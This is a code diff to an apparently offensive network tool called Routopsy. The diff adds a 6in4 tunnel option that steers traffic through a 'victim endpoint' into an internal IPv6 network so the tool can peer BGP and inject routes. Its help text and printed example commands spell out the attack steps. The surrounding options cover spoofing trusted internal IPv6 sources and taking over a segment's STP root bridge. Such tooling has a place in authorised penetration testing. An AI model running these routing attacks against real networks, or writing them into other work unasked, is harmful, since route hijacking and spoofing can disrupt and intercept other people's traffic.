@@ -490,6 +490,61 @@ def run_gre_inject(interface, target, inner_target, inner_src, spoof_src, key,
               'target network to confirm delivery.')
 
 
+def run_sit_connect(interface, target, local_ip, routes, disconnect):
+    """Self-contained kernel-6in4 plumbing for the IPv6 routing follow-through.
+
+    Creates (or with ``disconnect`` removes) a kernel 6in4 tunnel to the victim
+    endpoint and steers the internal IPv6 target(s) through it, so Routopsy's
+    normal --scan/--attack engine can peer **IPv6 BGP** over the decap with no
+    engine changes. The 6in4 analogue of --ipip-connect; the inner route's source
+    is pinned to our underlay IPv6 so the internal peer's replies return to us.
+    """
+    from routopsy.protocols import sit
+
+    ifname = sit.sit_interface_name()
+
+    if disconnect:
+        print(Fore.YELLOW + Style.BRIGHT + '[-]Removing kernel 6in4 tunnel {}'.format(ifname))
+        if sit.tear_down_sit(ifname):
+            print(Fore.GREEN + Style.BRIGHT + '[+]Removed {}'.format(ifname))
+        else:
+            print(Fore.RED + Style.BRIGHT +
+                  '[-]Could not remove {} (already gone, or not root?).'.format(ifname))
+        return
+
+    route_list = []
+    if routes:
+        route_list = [r.strip() for r in str(routes).split(',') if r.strip()]
+
+    underlay6 = sit._default_inner_src(interface)
+    print(Fore.YELLOW + Style.BRIGHT +
+          '[-]Bringing up kernel 6in4 {} -> {} via {} (inner src {})'.format(
+              ifname, target, interface, underlay6 or '?'))
+    try:
+        sit.bring_up_sit(target, interface, inner_cidr=local_ip,
+                         routes=route_list, name=ifname, local_underlay6=underlay6)
+    except Exception as exc:
+        print(Fore.RED + Style.BRIGHT +
+              '[-]Failed to bring up {}: {}\n'
+              '    Needs root (run under sudo) and the sit kernel module.'.format(
+                  ifname, exc))
+        sys.exit(1)
+
+    print(Fore.GREEN + Style.BRIGHT + '[+]{} is up{}{}'.format(
+        ifname,
+        ' with {}'.format(local_ip) if local_ip else '',
+        ' routing {}'.format(', '.join(route_list)) if route_list else ''))
+    print(Fore.CYAN + Style.BRIGHT +
+          '[+]Traffic to the routed IPv6 target(s) now goes 6in4->{} (decapsulated '
+          'inward). Replies return to your underlay IPv6 un-encapsulated, so peer '
+          'IPv6 BGP (TCP tolerates the asymmetry; OSPFv3 will not), e.g.:\n'
+          '      sudo -E uv run routopsy --scan --attack --protocol bgp '
+          '--interface {} --target <internal-v6-bgp-peer> --inject <v6-prefix>\n'
+          '    When done, tear it down:\n'
+          '      sudo -E uv run routopsy --sit-connect {} --sit-disconnect'.format(
+              target, interface, target))
+
+
 def run_ipip_connect(interface, target, local_ip, routes, disconnect):
     """Self-contained kernel-IP-in-IP plumbing for Phase 3 routing follow-through.
 
@@ -1419,6 +1474,10 @@ def cli():
     parser.add_argument('--sit-spoof-src', required=False, metavar='IP6', help='Forge this inner IPv6 source for --sit-inject (spoof a trusted internal host onto the far segment). One-way: replies route to the forged address, not to you. Without it, the inner source defaults to a global IPv6 on --interface (round-trips).')
     parser.add_argument('--sit-count', required=False, type=int, default=3, metavar='N', help='Number of inner packets to inject for --sit-inject (default 3).')
     parser.add_argument('--sit-listen', required=False, type=float, default=0.0, metavar='SECONDS', help='For --sit-inject: capture replies to the inner IPv6 source for this many seconds (confirms a live foothold when the source is your own/reachable address).')
+    parser.add_argument('--sit-connect', required=False, metavar='ENDPOINT_IP', help='6in4 IPv6 routing follow-through: create a kernel 6in4 tunnel to the endpoint and steer --sit-route IPv6 target(s) through it, giving routopsy\'s --scan/--attack engine a real interface into the far IPv6 network (reachable via the decap). The inner route source is pinned to your underlay IPv6 so replies return un-encapsulated — peer IPv6 BGP (TCP tolerates it; OSPFv3 will not). Needs --interface (underlay dev) and root. Remove with --sit-disconnect.')
+    parser.add_argument('--sit-local-ip', required=False, metavar='CIDR', help='Inner/overlay IPv6 address to assign to the kernel 6in4 tunnel for --sit-connect, e.g. 2001:db8:ff::66/64 (optional).')
+    parser.add_argument('--sit-route', required=False, metavar='CIDR[,CIDR...]', help='Internal IPv6 destination(s) to route through the --sit-connect tunnel (e.g. an internal BGP peer /128). Comma-separated.')
+    parser.add_argument('--sit-disconnect', required=False, action='store_true', help='Tear down the kernel 6in4 tunnel created by --sit-connect.')
     parser.add_argument('--lldp-scan', required=False, action='store_true', help='L2 recon (self-contained, passive): listen for LLDP (802.1AB) announcements on --interface and report each neighbour\'s identity, model, port, management address and VLAN membership. LLDP is announce-only (~30s interval), so pair with --scan-timeout (default 35s listen).')
     parser.add_argument('--stp-scan', required=False, action='store_true', help='L2 recon (self-contained, passive): listen for STP/RSTP BPDUs on --interface and report the current root bridge, every transmitting bridge, and whether we could win the root election. Pair with --scan-timeout (default 10s).')
     parser.add_argument('--stp-takeover', required=False, action='store_true', help='L2 attack (self-contained): become the STP root bridge on --interface by emitting superior BPDUs, then verify the segment accepted us. DISRUPTIVE -- reshapes a live L2 topology. Priority via --stp-priority (default 0); hold for --scan-timeout seconds (default 30).')
@@ -1564,6 +1623,17 @@ def cli():
         run_sit_inject(args.interface, args.sit_inject, args.sit_inner_target,
                        args.sit_inner_src, args.sit_spoof_src,
                        args.sit_count, args.sit_listen)
+        sys.exit(0)
+
+    # --sit-connect is the 6in4 kernel-tunnel plumbing: create/remove a kernel
+    # sit netdev so the normal engine can peer IPv6 BGP over the decap.
+    if args.sit_connect:
+        if not args.sit_disconnect:
+            if not args.interface or not utility.check_if_interface_exists(args.interface):
+                print('Please provide a valid --interface (underlay device) for --sit-connect.')
+                sys.exit(1)
+        run_sit_connect(args.interface, args.sit_connect, args.sit_local_ip,
+                        args.sit_route, args.sit_disconnect)
         sys.exit(0)
 
     # --vxlan-inject is the Phase 2 companion: a self-contained overlay
